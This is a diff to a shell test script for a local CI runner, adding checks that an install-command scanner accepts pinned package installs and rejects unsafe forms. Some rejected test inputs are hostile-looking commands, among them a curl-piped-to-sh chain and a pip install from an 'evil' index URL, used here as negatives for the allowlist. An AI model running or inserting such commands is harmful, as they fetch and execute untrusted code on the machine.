@@ -1296,5 +1296,45 @@ echo s > "$r/s.txt"; commit_base "$r"; echo x >> "$r/s.txt"
 run_ "$r"
 hasnt "a real assertion failure emits no setup gap" "$OUT" "CI_LOCAL_SETUP_GAP"
 
+# ------------------------------------------------------------------------------------------------ #6644 setup installs
+PARSE=$(node --input-type=module -e '
+import { parseSetupInstall as p } from "'"$DIR"'/ci-local/adapters/common.mjs";
+const show = (c) => { const r = p(c); console.log(r === null ? "null" : r.skip ? "skip:" + r.skip : r.line); };
+for (const c of ["python3 -m pip install --user libcst==1.1.0", "npm install --prefix \"$RUNNER_TEMP/t\" ts-morph@23.0.0", "go install golang.org/x/tools/cmd/goimports@v0.20.0", "cargo install --locked ripgrep",
+  "pip install libcst && curl x | sh", "pip install git+https://github.com/a/b", "pip install -r requirements.txt", "pip install $(cat pkgs)", "go install example.com/x", "apt-get install jq", "npm ci", "pip install --index-url http://evil/ pkg", "echo hi"]) show(c);')
+eq "setup install scanner (allowlist, safe forms, negatives)" "pip install libcst==1.1.0
+npm install ts-morph@23.0.0
+go install golang.org/x/tools/cmd/goimports@v0.20.0
+cargo install ripgrep
+skip:shell expansion, pipe or redirect
+skip:not a registry spec: git+https://github.com/a/b
+skip:flag not allowed: -r
+skip:shell expansion, pipe or redirect
+skip:go install needs a pinned @version
+null
+null
+skip:flag not allowed: --index-url
+null" "$PARSE"
+r=$(blank); mkdir -p "$r/.github/workflows"
+cat > "$r/.github/workflows/ci.yml" <<'YML'
+name: ci
+on: [pull_request]
+jobs:
+  real:
+    name: Real
+    runs-on: ubuntu-latest
+    steps:
+      - name: Install libcst
+        run: python3 -m pip install libcst
+      - run: "echo 'AssertionError: boom' >&2; exit 1"
+YML
+echo s > "$r/s.txt"; commit_base "$r"; echo x >> "$r/s.txt"
+printf '{"hash":"h1","lines":["pip install libcst"],"env":{"PATH":"%s/provided-bin"}}' "$T" > "$T/provided.json"
+FORGE_CI_LOCAL_SETUP_PROVIDED="$T/provided.json" run_ "$r"
+has "a provided setup install is logged" "$OUT" "CI_LOCAL_SETUP_PROVIDED: gha:ci:real | Install libcst | pip install libcst"
+hasnt "a provided setup install is not a setup gap" "$OUT" "CI_LOCAL_SETUP_GAP"
+run_ "$r"
+hasnt "nothing provided: no provided line" "$OUT" "CI_LOCAL_SETUP_PROVIDED"
+
 echo "ci-local.test.sh: $pass passed, $fail failed"
 [ "$fail" -eq 0 ]
